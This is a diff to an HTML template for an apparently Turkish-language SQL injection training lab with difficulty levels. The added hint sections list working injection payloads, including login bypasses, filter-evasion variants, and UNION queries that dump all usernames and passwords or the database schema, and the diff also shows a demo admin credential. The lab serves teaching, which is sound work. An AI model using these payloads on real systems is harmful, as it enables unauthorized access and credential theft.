@@ -13,8 +13,13 @@
 <div class="panel">
   <strong>Seviye: {{ level|upper }}</strong>
   <p class="muted">{{ info }}</p>
+  {% if level == 'impossible' %}
+  <div class="code">SELECT id, username, role FROM users
+WHERE username = <b>?</b> AND password = <b>?</b></div>
+  {% else %}
   <div class="code">SELECT id, username, role FROM users
 WHERE username='<b>{girdi}</b>' AND password='<b>{girdi}</b>'</div>
+  {% endif %}
 </div>
 
 <div class="panel">
@@ -42,17 +47,77 @@ WHERE username='<b>{girdi}</b>' AND password='<b>{girdi}</b>'</div>
   {% endif %}
 </div>
 
-<div class="panel">
-  <h3>İpucu</h3>
-  <p class="muted">
+<details class="reveal">
+  <summary>💡 İpucu</summary>
+  <div class="reveal-body">
     {% if level == 'low' %}
-      Klasik: kullanıcı adına <code>' OR '1'='1' -- </code> yaz.
+      Filtre yok, birçok yol çalışır:
+      <ul>
+        <li>Kullanıcı adı: <code>' OR '1'='1' -- </code> (parola boş kalabilir)</li>
+        <li>Kullanıcı adı: <code>' OR '1'='1' #</code></li>
+        <li>Kullanıcı adı: <code>' OR '1'='1' /*</code></li>
+        <li>Kullanıcı adı: <code>' OR 1=1 -- </code></li>
+        <li>Hem kullanıcı adına hem parolaya: <code>' OR '1'='1</code> (tırnaklar dengeleniyor, yoruma gerek yok)</li>
+        <li>Hedefli: kullanıcı adı <code>admin' -- </code> (parolayı devre dışı bırakır, admin olarak girer)</li>
+        <li>UNION ile tek satır veri sızdırma: kullanıcı adı
+          <code>' UNION SELECT 1,'x','admin' -- </code></li>
+        <li><strong>Tüm tabloyu tek seferde çekmek</strong> için sonuç
+          <code>fetchone()</code> ile tek satır döndüğünden <code>group_concat</code>
+          ile tüm kullanıcı/parolaları o tek satıra sıkıştır — kullanıcı adı:
+          <code>' UNION SELECT group_concat(username||':'||password),'x','x' FROM users -- </code>
+          (parola alanı boş kalabilir; sonuç "id" sütununda
+          <code>kullanici1:parola1,kullanici2:parola2,...</code> şeklinde görünür)</li>
+        <li>Tablo/şema keşfi: kullanıcı adı
+          <code>' UNION SELECT sql,1,2 FROM sqlite_master -- </code>
+          (veritabanı yapısını sızdırır)</li>
+      </ul>
     {% elif level == 'medium' %}
-      Boşluklar siliniyor — boşluksuz bir yük dene, örn. <code>admin'--</code>.
+      Yorum işaretleri siliniyor (<code>--</code>, <code>#</code>, <code>/*</code>, <code>*/</code>),
+      bu yüzden yorumsuz, tırnağı kapatan yollar gerekir:
+      <ul>
+        <li>Hem kullanıcı adına hem parolaya: <code>' OR '1'='1</code></li>
+        <li>Hem kullanıcı adına hem parolaya: <code>' OR 1=1 OR '1'='1</code></li>
+        <li>Hedefli: kullanıcı adı <code>admin' OR '1'='1</code>, parola boş/rastgele</li>
+        <li>Not: filtre yalnızca tam eşleşen dizileri siler — <code>-- -</code> gibi
+          içine ekstra karakter koyarak da atlatılabilir, ama en garantisi yorum
+          kullanmadan tırnakları dengelemektir.</li>
+        <li><strong>Tüm tabloyu çekmek</strong> için yorum satırına gerek yok —
+          <code>AND password='...'</code> kısmını her zaman doğru yapacak şekilde
+          <code>OR</code> ile devreye sokman yeterli:<br>
+          kullanıcı adı: <code>' UNION SELECT group_concat(username||':'||password),'x','x' FROM users WHERE '1'='1</code><br>
+          parola: <code>' OR '1'='1</code><br>
+          (operatör önceliği sayesinde <code>('1'='1' AND password='...') OR '1'='1'</code>
+          her zaman doğru olur, filtre satırları elemez ve tüm veriler tek satırda döner)</li>
+      </ul>
+    {% elif level == 'high' %}
+      Boşluk/tab, <code>--</code> ve or/and/union/select kelimeleri (WAF regex ile)
+      engelli. Bu yüzden OR tabanlı enjeksiyon çalışmaz, ama satır içi yorumla
+      sorgunun geri kalanı iptal edilebilir — bu yöntem boşluk ya da yasaklı kelime
+      içermez:
+      <ul>
+        <li>Kullanıcı adı: <code>admin'/*</code> (parola alanı boş kalabilir; sorgu
+          <code>...username='admin'/*' AND password='...'</code> haline gelir ve
+          <code>/*</code>'den sonrası yorum sayılır)</li>
+        <li>Kullanıcı adı: <code>x'/*</code> — herhangi geçerli bir kullanıcı adı
+          bulmak için deneme yapılabilir</li>
+        <li>Alan adı bilinmiyorsa kaba kuvvetle kullanıcı adları denenip her
+          birinde <code>'/*</code> eklenebilir</li>
+        <li><strong>Tüm tabloyu çekmek burada mümkün değil:</strong> WAF
+          <code>union</code> ve <code>select</code> kelimelerini de kelime bazında
+          yasakladığından UNION tabanlı veri sızdırma engellenir — bu seviyede
+          sadece kimlik doğrulama atlatılabilir, toplu veri çekilemez.</li>
+      </ul>
     {% else %}
-      Boşluk ve <code>--</code> engelli. Sorguyu blok yorumla kes:
-      <code>admin'/*</code> gibi.
+      Bu seviye güvenli — hiçbir enjeksiyonla atlatılamaz. Yalnızca geçerli kimlik
+      bilgisi çalışır (örn. <code>admin</code> / <code>s3cr3t_admin_pw</code>).
     {% endif %}
-  </p>
-</div>
+  </div>
+</details>
+
+<details class="reveal">
+  <summary>📄 Kaynak kodu (sunucu tarafı)</summary>
+  <div class="reveal-body">
+    <div class="code">{{ source }}</div>
+  </div>
+</details>
 {% endblock %}
